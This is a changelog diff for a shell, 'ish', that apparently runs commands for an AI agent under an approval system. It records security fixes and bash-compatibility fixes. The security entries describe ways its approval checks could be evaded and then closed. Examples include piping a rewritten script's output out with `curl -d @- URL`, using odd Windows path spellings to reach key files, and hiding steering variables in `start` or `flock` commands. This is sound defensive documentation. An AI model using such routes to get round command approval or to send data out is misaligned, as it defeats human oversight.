@@ -7,6 +7,28 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ## [Unreleased]
 
+### Shell language (round 96c)
+
+- **Security (`ish -b`, agent mode):**
+  - S-H1: a program that reads a pipeline whose stages run at the same time is given all of its input before it starts, and its approval binds a digest of those bytes (`|stdin sha256:...`). The stages before it run to their end, held within the memory budget (past a quarter of it the run ends with E_BUDGET_EXCEEDED). Round 94c bound a digest of the earlier commands' text, so `sh gen.sh | curl -d @- URL` sent a rewritten `gen.sh`'s output on the old approval (a script run as a command has no approval of its own), as did a program that reads a file it does not name. Only a literal in-process `yes` is still bound by its words and streams. Human mode streams as before.
+  - S-M2: on Windows a program's word is read as the MSYS runtime reads it in more spellings: a mount prefix in any case (`/TMP/x`, `/Tmp/x`), `..` collapsed after a mount (`/tmp/../tmp/x`, `/usr/bin/../../x`), and `/proc/self/root` and `/proc/self/cwd` nested in each other (`/proc/self/root/proc/self/cwd/x`, `/PROC/SELF/CWD/x`). A key file named so is E_POLICY_DENY, and another file is bound by its content.
+  - S-L4: the command of `start ""`, `start "title" /b`, `start /affinity N`, `start /node N`, `flock f -c "CMD"` and `parallel ::: "CMD"` is judged as the program, so a steering variable in it is refused (exit 77).
+  - S-L5: a variable exported bare and assigned later (`export TZ; TZ=/etc/x; env true`) is refused before an approval token is issued, not after.
+  - S-L7: `xargs PROG` binds the content of each file named on its input (`echo p.py | xargs python`, `xargs python < list`, also through a wrapper).
+- **Fixed (`ish -b` pipelines):**
+  - B-H1: `head -n -N`, `head -c -N` (`--lines=-N`, `-n-N`) after a program read all of its output (they printed what had come in the first block).
+  - B-H2: a `seq` or `timeout` first stage, an endless device (`cat /dev/zero | env head -c 3`, `cat /dev/urandom | od ...`) and a `sed` that runs as a program (`sed 's/y/z/w f'`) stream into a program stage; an in-process `seq` writes as it goes and stops when its reader is done.
+  - B-H3: a program inside `$( )` in a `while read` loop over a program's pipe leaves the rest of the loop's input (`env seq 3 | while read a; do x=$(env echo s); echo $a$x; done` prints three lines).
+  - B-M1: a program is no longer ended a second after its reader is done. On Windows the reader's end of the pipe is kept and the program is ended at its first write after that (status 141), as SIGPIPE ends it in bash; one that writes nothing more runs to its end (`sh -c 'echo a; sleep 2; touch done' | head -1` creates `done`). Elsewhere the OS's SIGPIPE does it.
+  - B-M2: `tr` fed by a program passes its output on in 4 KiB blocks, so its status under `pipefail` is bash's (`env printf 'a\nb\n' | tr a A | head -1` is 0).
+  - B-M3: `>f 2>f` opens `f` twice, as bash does, so the error output overlays the start of the standard output (`echo out >f 2>f; ... >&2` gives bash's bytes); `2>&1` still shares one file.
+  - S-L6: after a pipeline whose stages run at the same time, each file it wrote (`tee f`, a program's `> f`) is recorded once, before it was truncated, and sealed when the last stage ends, so `undo` restores it (it gave E_BAD_STATE "changed after this step" when a slower stage wrote the file after the first one ended).
+  - B-L1: an arithmetic error about a constant names the expression up to that constant, as bash does (`$(( 1 + 2#z + 1 ))` names `1 + 2#z`; `$(( 1e3 ))` names `1e3`, not `1e3 `).
+  - B-L6: a command word with a `/` that ends in `/` is bash's `Is a directory` (126) or `No such file or directory` (127), not "program path has no file name".
+  - B-L7: an obsolete count that is not the first word (`head -q -1 f`, `tail -q -1 f`) is GNU's error (status 1).
+  - Not changed: B-M4, a `cd` in a stage of a pipeline with a program (`env yes | { cd d; env head -1; }`), still runs on the earlier path, since `cd` changes the directory of the whole process the stages share.
+  - Round 94's CI failure on Linux and macOS (`posix_round68c`): a pipeline of in-process stages only whose later stages are readers the timing model knows (`while true; do touch f$i; ...; done | { read a; }`, `... | while read a; do ...; break; done`) runs on the round 68c timing model again, so the number of files it leaves is bash's on every platform rather than a race between threads.
+
 ### Security (round 94a)
 
 - **Fixed (a URL whose host two parsers read differently, S-M1):**
